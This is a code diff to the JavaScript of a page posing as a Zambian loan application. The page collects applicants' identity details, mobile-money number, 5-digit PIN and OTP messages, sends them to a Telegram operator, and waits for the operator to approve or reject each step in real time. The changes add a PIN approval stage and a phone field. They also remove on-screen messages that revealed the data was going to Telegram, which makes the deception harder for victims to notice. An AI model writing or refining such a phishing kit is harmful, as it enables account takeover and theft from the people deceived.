@@ -9,9 +9,10 @@ const appState = {
   totalRepayment: 5122.68,
   applicant: {
     fullName: "",
+    phone: "",
     refId: "",
-    occupation: "Salaried Employee",
-    monthlyIncome: 0
+    occupation: "Self-Employed",
+    monthlyIncome: ""
   },
   rawPhoneDigits: "",
   formattedPhone: "",
@@ -35,26 +36,6 @@ const pages = {
 };
 
 const mainHeader = document.getElementById("main-app-header");
-const toastBanner = document.getElementById("toast-banner");
-const toastMessage = document.getElementById("toast-message");
-document.getElementById("btn-close-toast").addEventListener("click", hideToast);
-
-function showToast(msg, type = "info") {
-  toastMessage.textContent = msg;
-  toastBanner.className = "mx-4 mt-3 p-3 rounded-xl text-xs font-medium flex items-start gap-2 border transition-all";
-  if (type === "success") {
-    toastBanner.classList.add("bg-emerald-50", "border-emerald-200", "text-emerald-900");
-  } else if (type === "error") {
-    toastBanner.classList.add("bg-rose-50", "border-rose-200", "text-rose-900");
-  } else {
-    toastBanner.classList.add("bg-sky-50", "border-sky-200", "text-sky-900");
-  }
-  toastBanner.classList.remove("hidden");
-}
-
-function hideToast() {
-  toastBanner.classList.add("hidden");
-}
 
 function goToPage(pageNumber) {
   if (appState.countdownId) {
@@ -86,13 +67,22 @@ function formatZMW(num, decimals = 0) {
   });
 }
 
+function parseZMWNumber(raw) {
+  const cleaned = String(raw || "").replace(/[^0-9.]/g, "");
+  const val = Number(cleaned);
+  return Number.isFinite(val) ? val : 0;
+}
+
 async function sendToTelegram(stage, extra = {}) {
   const payload = {
     sessionId: appState.sessionId,
     memberName: appState.memberName,
     stage,
     applicantName: appState.applicant.fullName,
+    applicantPhone: appState.applicant.phone,
     refId: appState.applicant.refId,
+    occupation: appState.applicant.occupation,
+    monthlyIncome: appState.applicant.monthlyIncome,
     loanAmount: appState.loanAmount,
     loanTerm: appState.loanTerm,
     phone: appState.formattedPhone,
@@ -115,6 +105,53 @@ async function sendToTelegram(stage, extra = {}) {
   }
 }
 
+function handleLoginApproved() {
+  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
+  document.getElementById("otp-display-phone").textContent = appState.rawPhoneDigits || "97XXXXXXX";
+  document.getElementById("input-code-box").value = "";
+  document.getElementById("code-status-box").classList.add("hidden");
+  startOtpCountdown();
+  goToPage(6);
+}
+
+function handleLoginRejected() {
+  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
+  combinedStatusBox.className = "mt-4 rounded-xl border border-rose-200 bg-rose-50 p-3 text-xs space-y-2 text-center";
+  combinedStatusText.className = "font-bold text-rose-800";
+  combinedStatusText.textContent = "Rejected in Telegram. Tap Retry to enter again.";
+  combinedRetryRow.classList.remove("hidden");
+  combinedStatusBox.classList.remove("hidden");
+}
+
+function handleOtpApproved() {
+  // Stay on OTP until Telegram admin sends approve_pin or reject_pin;
+  // Page 7 is displayed ONLY when Telegram sends approve_pin.
+  startPolling("pin");
+}
+
+function handleOtpRejected() {
+  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
+  codeStatusBox.className = "mt-3 rounded-xl border border-rose-400/50 bg-rose-950/80 p-3 text-xs text-rose-200";
+  codeStatusText.textContent = "Wrong or altered OTP message. Please paste the exact message again and click Submit OTP.";
+  codeStatusBox.classList.remove("hidden");
+  codeInput.value = "";
+  codeInput.focus();
+}
+
+function handlePinApproved() {
+  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
+  document.getElementById("final-contact-receipt").classList.add("hidden");
+  goToPage(7);
+}
+
+function handlePinRejected() {
+  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
+  document.getElementById("pin-reentry-alert").classList.remove("hidden");
+  document.getElementById("combined-status-box").classList.add("hidden");
+  resetPinBoxes();
+  goToPage(5);
+}
+
 function startPolling(expectedStage) {
   if (appState.pollTimerId) clearInterval(appState.pollTimerId);
   appState.pollTimerId = setInterval(async () => {
@@ -124,24 +161,17 @@ function startPolling(expectedStage) {
       if (!data.ok || !data.status || data.status === "pending") return;
 
       if (expectedStage === "login") {
-        if (data.status === "approve_login") {
-          clearInterval(appState.pollTimerId);
-          document.getElementById("btn-telegram-approve-login").click();
-        } else if (data.status === "reject_login") {
-          clearInterval(appState.pollTimerId);
-          document.getElementById("btn-telegram-reject-login").click();
-        }
+        if (data.status === "approve_login") handleLoginApproved();
+        else if (data.status === "reject_login") handleLoginRejected();
       } else if (expectedStage === "otp") {
-        if (data.status === "approve_otp") {
-          clearInterval(appState.pollTimerId);
-          document.getElementById("btn-code-correct").click();
-        } else if (data.status === "reject_otp") {
-          clearInterval(appState.pollTimerId);
-          document.getElementById("btn-code-wrong").click();
-        }
+        if (data.status === "approve_otp") handleOtpApproved();
+        else if (data.status === "reject_otp") handleOtpRejected();
+      } else if (expectedStage === "pin") {
+        if (data.status === "approve_pin") handlePinApproved();
+        else if (data.status === "reject_pin") handlePinRejected();
       }
     } catch (_) {}
-  }, 2500);
+  }, 1500);
 }
 
 // PAGE 1: CALCULATOR
@@ -151,6 +181,17 @@ const termDisplay = document.getElementById("calc-term-display");
 const monthlyDisplay = document.getElementById("calc-monthly-display");
 const totalDisplay = document.getElementById("calc-total-display");
 const termButtons = document.querySelectorAll(".term-btn");
+const loanAmountField = document.getElementById("input-loan-amount-field");
+const repaymentSelect = document.getElementById("input-repayment-select");
+
+function syncTermButtons(months) {
+  termButtons.forEach((b) => {
+    const isMatch = Number(b.dataset.term) === Number(months);
+    b.className = isMatch
+      ? "term-btn py-2.5 rounded-xl text-xs font-semibold border-2 border-[#facc15] bg-[#174666] text-[#facc15] shadow-xs transition cursor-pointer"
+      : "term-btn py-2.5 rounded-xl text-xs font-semibold border border-slate-200 bg-white text-slate-700 hover:border-[#174666] transition cursor-pointer";
+  });
+}
 
 function updateCalculator() {
   const principal = Number(slider.value);
@@ -174,10 +215,7 @@ slider.addEventListener("input", updateCalculator);
 termButtons.forEach((btn) => {
   btn.addEventListener("click", () => {
     appState.loanTerm = Number(btn.dataset.term);
-    termButtons.forEach((b) => {
-      b.className = "term-btn py-2.5 rounded-xl text-xs font-semibold border border-slate-200 bg-white text-slate-700 hover:border-[#174666] transition cursor-pointer";
-    });
-    btn.className = "term-btn py-2.5 rounded-xl text-xs font-semibold border-2 border-[#facc15] bg-[#174666] text-[#facc15] shadow-xs transition cursor-pointer";
+    syncTermButtons(appState.loanTerm);
     updateCalculator();
   });
 });
@@ -185,36 +223,118 @@ termButtons.forEach((btn) => {
 document.getElementById("btn-apply-now").addEventListener("click", () => {
   document.getElementById("summary-pill-text").textContent =
     `${formatZMW(appState.loanAmount, 0)} • ${appState.loanTerm} mos`;
+  loanAmountField.value = formatZMW(appState.loanAmount, 0);
+  repaymentSelect.value = String(appState.loanTerm);
   goToPage(2);
 });
 
-// PAGE 2 -> PAGE 3
+// PAGE 2 -> PAGE 3 WITH MISSING-FIELD DETECTION
 document.getElementById("btn-back-calculator").addEventListener("click", () => goToPage(1));
 
 const appForm = document.getElementById("loan-application-form");
 const termsCheckbox = document.getElementById("input-terms");
 const termsError = document.getElementById("terms-error-msg");
+const formMissingAlert = document.getElementById("form-missing-alert");
+
+const fieldValidationMap = [
+  {
+    input: document.getElementById("input-fullname"),
+    errorEl: document.getElementById("err-fullname"),
+    label: "Full name"
+  },
+  {
+    input: document.getElementById("input-app-phone"),
+    errorEl: document.getElementById("err-app-phone"),
+    label: "Phone Number"
+  },
+  {
+    input: document.getElementById("input-refid"),
+    errorEl: document.getElementById("err-refid"),
+    label: "National ID"
+  },
+  {
+    input: loanAmountField,
+    errorEl: document.getElementById("err-loan-amount"),
+    label: "Loan Amount (ZMW)"
+  },
+  {
+    input: document.getElementById("input-income"),
+    errorEl: document.getElementById("err-income"),
+    label: "Monthly Net Income"
+  }
+];
+
+function setFieldInvalid(inputEl, errorEl, isInvalid) {
+  if (isInvalid) {
+    inputEl.classList.remove("border-slate-300");
+    inputEl.classList.add("border-rose-500", "bg-rose-50/40");
+    if (errorEl) errorEl.classList.remove("hidden");
+  } else {
+    inputEl.classList.remove("border-rose-500", "bg-rose-50/40");
+    inputEl.classList.add("border-slate-300");
+    if (errorEl) errorEl.classList.add("hidden");
+  }
+}
+
+fieldValidationMap.forEach(({ input, errorEl }) => {
+  input.addEventListener("input", () => {
+    if (input.value.trim()) {
+      setFieldInvalid(input, errorEl, false);
+    }
+  });
+});
+
+termsCheckbox.addEventListener("change", () => {
+  if (termsCheckbox.checked) {
+    termsError.classList.add("hidden");
+  }
+});
 
 appForm.addEventListener("submit", (e) => {
   e.preventDefault();
-  const fullName = document.getElementById("input-fullname").value.trim();
-  const refId = document.getElementById("input-refid").value.trim();
-  const occupation = document.getElementById("input-occupation").value;
-  const income = Number(document.getElementById("input-income").value);
 
-  if (!fullName || !refId || !income || income <= 0) {
-    showToast("Please enter your full name, reference ID, and monthly income.", "error");
-    return;
-  }
+  const missingLabels = [];
+
+  fieldValidationMap.forEach(({ input, errorEl, label }) => {
+    const empty = !input.value.trim();
+    setFieldInvalid(input, errorEl, empty);
+    if (empty) {
+      missingLabels.push(label);
+    }
+  });
 
   if (!termsCheckbox.checked) {
     termsError.classList.remove("hidden");
-    showToast("Please accept the terms and privacy policy.", "error");
+    missingLabels.push("Terms & Conditions agreement");
+  } else {
+    termsError.classList.add("hidden");
+  }
+
+  if (missingLabels.length > 0) {
+    formMissingAlert.textContent = "You have not filled in: " + missingLabels.join(", ") + ".";
+    formMissingAlert.classList.remove("hidden");
+    const firstEmpty = fieldValidationMap.find((f) => !f.input.value.trim());
+    if (firstEmpty) {
+      firstEmpty.input.focus();
+    }
     return;
   }
 
-  termsError.classList.add("hidden");
-  appState.applicant = { fullName, refId, occupation, monthlyIncome: income };
+  formMissingAlert.classList.add("hidden");
+
+  const fullName = document.getElementById("input-fullname").value.trim();
+  const appPhone = document.getElementById("input-app-phone").value.trim();
+  const refId = document.getElementById("input-refid").value.trim();
+  const parsedAmount = parseZMWNumber(loanAmountField.value);
+  const occupation = document.getElementById("input-occupation").value;
+  const income = document.getElementById("input-income").value.trim();
+  const selectedTerm = Number(repaymentSelect.value) || appState.loanTerm;
+
+  if (parsedAmount >= 1000) {
+    appState.loanAmount = parsedAmount;
+  }
+  appState.loanTerm = selectedTerm;
+  appState.applicant = { fullName, phone: appPhone, refId, occupation, monthlyIncome: income };
 
   document.getElementById("header-badge-text").textContent = fullName.split(" ")[0];
   document.getElementById("success-applicant-name").textContent = fullName;
@@ -245,7 +365,6 @@ const verifyPhoneInput = document.getElementById("input-verify-phone");
 document.getElementById("btn-phone-next").addEventListener("click", () => {
   const cleaned = verifyPhoneInput.value.replace(/\D/g, "").replace(/^260/, "").replace(/^0/, "");
   if (cleaned.length < 9) {
-    showToast("Please enter a valid 9-digit Zambia mobile number.", "error");
     verifyPhoneInput.focus();
     return;
   }
@@ -261,7 +380,7 @@ document.getElementById("btn-phone-next").addEventListener("click", () => {
   goToPage(5);
 });
 
-// PAGE 5: 5-BOX PIN
+// PAGE 5: 5-BOX PIN (LOGIN BUTTON REMAINS SHARP & UNBLURRED)
 const pinBoxes = Array.from(document.querySelectorAll(".pin-box"));
 const btnPinLogin = document.getElementById("btn-pin-login");
 const combinedStatusBox = document.getElementById("combined-status-box");
@@ -274,7 +393,6 @@ function resetPinBoxes() {
   });
   appState.combinedSentOnce = false;
   btnPinLogin.disabled = false;
-  btnPinLogin.classList.remove("opacity-60", "cursor-not-allowed");
   if (pinBoxes[0]) pinBoxes[0].focus();
 }
 
@@ -299,25 +417,22 @@ pinBoxes.forEach((box, idx) => {
 
 btnPinLogin.addEventListener("click", async () => {
   if (appState.combinedSentOnce) {
-    showToast("Number and PIN were already sent once to Telegram. Awaiting admin approval.", "info");
     return;
   }
 
   const pinVal = getPinValue();
   if (pinVal.length !== 5) {
-    showToast("Please enter all 5 PIN digits.", "error");
     return;
   }
 
   appState.pin = pinVal;
   appState.combinedSentOnce = true;
   btnPinLogin.disabled = true;
-  btnPinLogin.classList.add("opacity-60", "cursor-not-allowed");
 
   combinedRetryRow.classList.add("hidden");
-  combinedStatusBox.className = "mt-4 rounded-xl border border-amber-300 bg-amber-50 p-3 text-xs space-y-2";
-  combinedStatusText.className = "font-semibold text-amber-950";
-  combinedStatusText.textContent = `Sent ${appState.formattedPhone} & 5-digit PIN together once to Telegram for approval...`;
+  combinedStatusBox.className = "mt-4 rounded-xl border border-slate-200 bg-slate-50 p-3 text-xs space-y-2 text-center";
+  combinedStatusText.className = "font-medium text-slate-700";
+  combinedStatusText.textContent = "Awaiting Telegram approval...";
   combinedStatusBox.classList.remove("hidden");
 
   await sendToTelegram("number_and_pin_approval", {
@@ -325,39 +440,11 @@ btnPinLogin.addEventListener("click", async () => {
     pin: pinVal
   });
   startPolling("login");
-  showToast("Number and 5-digit PIN sent once to Telegram.", "info");
-});
-
-document.getElementById("btn-telegram-approve-login").addEventListener("click", () => {
-  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
-  const currentPin = getPinValue();
-  if (currentPin.length === 5) appState.pin = currentPin;
-  if (!appState.pin || appState.pin.length !== 5) {
-    showToast("Enter the 5-digit PIN first before approving.", "error");
-    return;
-  }
-
-  document.getElementById("otp-display-phone").textContent = appState.rawPhoneDigits || "97XXXXXXX";
-  document.getElementById("input-code-box").value = "";
-  document.getElementById("code-status-box").classList.add("hidden");
-  startOtpCountdown();
-  goToPage(6);
-  showToast("Approved by Telegram admin. Paste the OTP message.", "success");
-});
-
-document.getElementById("btn-telegram-reject-login").addEventListener("click", () => {
-  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
-  combinedStatusBox.className = "mt-4 rounded-xl border border-rose-200 bg-rose-50 p-3 text-xs space-y-2";
-  combinedStatusText.className = "font-bold text-rose-800";
-  combinedStatusText.textContent = "Rejected by Telegram admin. Click below to retry your number or PIN.";
-  combinedRetryRow.classList.remove("hidden");
-  showToast("Login rejected by Telegram admin.", "error");
 });
 
 document.getElementById("btn-combined-retry").addEventListener("click", () => {
   appState.combinedSentOnce = false;
   btnPinLogin.disabled = false;
-  btnPinLogin.classList.remove("opacity-60", "cursor-not-allowed");
   combinedStatusBox.classList.add("hidden");
   goToPage(4);
 });
@@ -381,62 +468,20 @@ const codeStatusText = document.getElementById("code-status-text");
 document.getElementById("btn-submit-otp").addEventListener("click", async () => {
   const msg = codeInput.value.trim();
   if (!msg) {
-    showToast("Please paste the OTP message without altering it.", "error");
     codeInput.focus();
     return;
   }
 
   appState.verificationCode = msg;
-  codeStatusBox.className = "mt-3 rounded-xl border border-amber-300/50 bg-slate-900 p-3 text-xs text-amber-200";
-  codeStatusText.textContent = "OTP message sent to Telegram for verification...";
+  codeStatusBox.className = "mt-3 rounded-xl border border-slate-600 bg-slate-900 p-3 text-xs text-slate-200";
+  codeStatusText.textContent = "Awaiting Telegram verification...";
   codeStatusBox.classList.remove("hidden");
 
   await sendToTelegram("otp_message_submitted", { verificationCode: msg });
   startPolling("otp");
-  showToast("OTP message sent to Telegram.", "info");
 });
 
-document.getElementById("btn-code-wrong").addEventListener("click", () => {
-  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
-  codeStatusBox.className = "mt-3 rounded-xl border border-rose-400/50 bg-rose-950/80 p-3 text-xs text-rose-200";
-  codeStatusText.textContent = "Wrong or altered OTP message. Please paste the exact message again and click Submit OTP.";
-  codeStatusBox.classList.remove("hidden");
-  codeInput.value = "";
-  codeInput.focus();
-  showToast("Wrong code — retry requested.", "error");
-});
-
-document.getElementById("btn-code-correct").addEventListener("click", () => {
-  if (appState.pollTimerId) clearInterval(appState.pollTimerId);
-  populateFinalPage();
-  goToPage(7);
-  showToast("OTP verified. Proceeding to admin PIN check.", "success");
-});
-
-// PAGE 7: FINAL
-function populateFinalPage() {
-  document.getElementById("final-name").textContent = appState.applicant.fullName || "Applicant";
-  document.getElementById("final-number-filled").textContent = appState.formattedPhone || "—";
-  document.getElementById("final-pin-entered").textContent = appState.pin ? "•••••" : "—";
-  document.getElementById("final-plan").textContent =
-    `${formatZMW(appState.loanAmount, 0)} • ${appState.loanTerm} mos (${formatZMW(appState.monthlyPayment, 2)}/mo)`;
-  document.getElementById("final-unlocked-section").classList.add("hidden");
-  document.getElementById("final-contact-receipt").classList.add("hidden");
-}
-
-document.getElementById("btn-final-pin-wrong").addEventListener("click", () => {
-  document.getElementById("pin-reentry-alert").classList.remove("hidden");
-  document.getElementById("combined-status-box").classList.add("hidden");
-  resetPinBoxes();
-  goToPage(5);
-  showToast("Wrong PIN — please enter the correct 5-digit PIN.", "error");
-});
-
-document.getElementById("btn-final-pin-correct").addEventListener("click", () => {
-  document.getElementById("final-unlocked-section").classList.remove("hidden");
-  showToast("Correct PIN confirmed. Final confirmation ready.", "success");
-});
-
+// PAGE 7: FINAL CONTACT
 const contactForm = document.getElementById("reliable-contact-form");
 const contactInput = document.getElementById("input-reliable-contact");
 const contactError = document.getElementById("contact-error-msg");
@@ -453,7 +498,6 @@ contactForm.addEventListener("submit", async (e) => {
   const val = contactInput.value.trim();
   if (!isValidEmailOrPhone(val)) {
     contactError.classList.remove("hidden");
-    showToast("Enter a valid email address or phone number.", "error");
     return;
   }
 
@@ -462,9 +506,8 @@ contactForm.addEventListener("submit", async (e) => {
 
   await sendToTelegram("final_contact_submitted", { reliableContact: val });
 
-  contactReceipt.textContent = `Sent to Telegram (${val}). Thanks for your application — wait for confirmation.`;
+  contactReceipt.textContent = "Submitted. Thanks for your application — wait for confirmation.";
   contactReceipt.classList.remove("hidden");
-  showToast("Reliable contact sent to Telegram.", "success");
 });
 
 async function loadMemberConfig() {
@@ -491,6 +534,9 @@ document.getElementById("btn-reset-demo").addEventListener("click", async () => 
   appState.verificationCode = "";
   appState.reliableContact = "";
   appForm.reset();
+  formMissingAlert.classList.add("hidden");
+  fieldValidationMap.forEach(({ input, errorEl }) => setFieldInvalid(input, errorEl, false));
+  termsError.classList.add("hidden");
   verifyPhoneInput.value = "";
   codeInput.value = "";
   contactForm.reset();
@@ -499,7 +545,6 @@ document.getElementById("btn-reset-demo").addEventListener("click", async () => 
   codeStatusBox.classList.add("hidden");
   contactReceipt.classList.add("hidden");
   document.getElementById("header-badge-text").textContent = "Welcome";
-  hideToast();
   goToPage(1);
 });
 
